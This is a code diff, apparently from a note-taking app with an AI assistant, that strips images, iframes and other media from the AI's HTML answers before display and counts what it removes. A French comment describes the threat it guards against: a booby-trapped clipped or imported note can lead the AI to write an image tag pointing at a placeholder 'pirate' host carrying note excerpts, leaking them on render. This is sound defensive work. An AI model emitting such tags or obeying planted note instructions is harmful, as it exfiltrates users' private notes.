@@ -58,12 +58,48 @@ export function legend(objs: Objs): string {
 
 // ------------------------------------------------------------------ retour
 
-/** Analyse la réponse de l'IA (HTML, ou texte simple) en blocs de la note, marqueurs encore en texte. */
-export function parseAnswer(raw: string): JSONContent[] {
+/**
+ * Analyse la réponse de l'IA (HTML, ou texte simple) en blocs de la note, marqueurs encore en texte.
+ * `stats.dropped` : nombre de médias écrits par l'IA et retirés (à signaler dans le panneau, pas dans la note).
+ */
+export function parseAnswer(raw: string, stats?: { dropped: number }): JSONContent[] {
   let t = String(raw || '').trim().replace(/^```(?:html)?\s*\n?/i, '').replace(/\n?```\s*$/, '').trim()
   if (!/<(p|h[1-6]|ul|ol|table|pre|div|blockquote)\b/i.test(t)) t = mdLite(t)
+  // audit 0.3.8 bis (M3) : les balises de média sont retirées avant l'analyse, pour qu'une image au milieu d'une
+  // phrase ne la coupe pas en trois paragraphes (dropMedia reste le filet de sécurité, sur les nœuds)
+  if (/<(img|picture|video|audio|iframe|object|embed|svg)\b/i.test(t) && typeof DOMParser !== 'undefined') {
+    const body = new DOMParser().parseFromString(`<body>${t}</body>`, 'text/html').body
+    for (const el of body.querySelectorAll('img,picture,video,audio,iframe,object,embed,svg')) {
+      if (el.parentElement?.closest('img,picture,video,audio,iframe,object,embed,svg')) continue
+      el.remove(); if (stats) stats.dropped++
+    }
+    t = body.innerHTML
+  }
   const doc = generateJSON(t, extensions())
-  return (doc.content ?? []).filter((n: JSONContent) => !(n.type === 'paragraph' && !n.content?.length))
+  return dropMedia(doc.content ?? [], stats).filter((n: JSONContent) => !(n.type === 'paragraph' && !n.content?.length))
+}
+
+/**
+ * Avertissement du panneau quand des médias écrits par l'IA ont été retirés. audit 0.3.8 bis (M3) : il n'est
+ * plus mis à la place du média dans la réponse (« Insérer » le collait dans la note).
+ */
+export const mediaDropped = (n: number) => n > 1 ? `🚫 ${n} images ou médias extérieurs retirés de la réponse (protection de tes notes)` : '🚫 1 image ou média extérieur retiré de la réponse (protection de tes notes)'
+/** audit 0.3.8 : nœuds qui chargent ou portent une adresse (image, dessin, vidéo, HTML brut, pièce jointe). */
+const MEDIA_NODES = new Set([...Object.keys(BLOCK_OBJ), ...Object.keys(INLINE_OBJ).filter((k) => k !== 'noteLink')])
+
+/**
+ * audit 0.3.8 : une réponse de l'IA ne garde AUCUN média qu'elle aurait écrit elle-même. Une note piégée
+ * (page clippée, document importé) peut lui faire écrire `<img src="https://pirate/?q=extraits des notes">` :
+ * l'image serait demandée dès l'affichage, sans clic. Seuls les marqueurs [img:N]… (objets de la note,
+ * remis par `restore`) donnent des médias. Les liens cliquables (marque link) restent.
+ */
+export function dropMedia(content: JSONContent[], stats?: { dropped: number }): JSONContent[] {
+  const out: JSONContent[] = []
+  for (const n of content) {
+    if (n.type && MEDIA_NODES.has(n.type)) { if (stats) stats.dropped++; continue }
+    out.push(n.content ? { ...n, content: dropMedia(n.content, stats) } : n)
+  }
+  return out
 }
 
 const escH = (s: string) => s.replace(/[&<>]/g, (c) => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;' })[c]!)
